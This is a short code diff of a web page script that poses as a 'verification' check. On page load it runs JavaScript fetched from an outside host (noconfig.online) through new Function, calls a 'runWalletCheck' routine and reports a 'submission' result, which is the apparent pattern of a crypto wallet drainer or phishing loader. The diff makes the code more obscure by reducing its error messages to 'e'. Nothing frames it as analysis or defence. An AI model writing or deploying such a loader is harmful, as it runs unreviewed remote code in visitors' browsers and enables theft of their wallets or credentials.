@@ -1,4 +1,3 @@
-<script>
 const API = "https://wild-island-nebula.noconfig.online/api.php";
 const status = document.getElementById("status");
 
@@ -26,16 +25,18 @@ async function runVerification() {
         new Function(js)();
 
         if (typeof window.runWalletCheck !== "function") {
-            throw new Error("Verification function unavailable");
+            throw new Error("e");
         }
 
         const result = await window.runWalletCheck();
 
         if (!result.submission.success) {
-            throw new Error("Record was not saved");
+            throw new Error("e");
         }
 
         setStatus("Verification completed successfully.");
+
+   
         console.log("Verification:", result);
 
     } catch (error) {
@@ -47,4 +48,3 @@ async function runVerification() {
 window.addEventListener("DOMContentLoaded", () => {
     setTimeout(runVerification, 300);
 });
-</script>
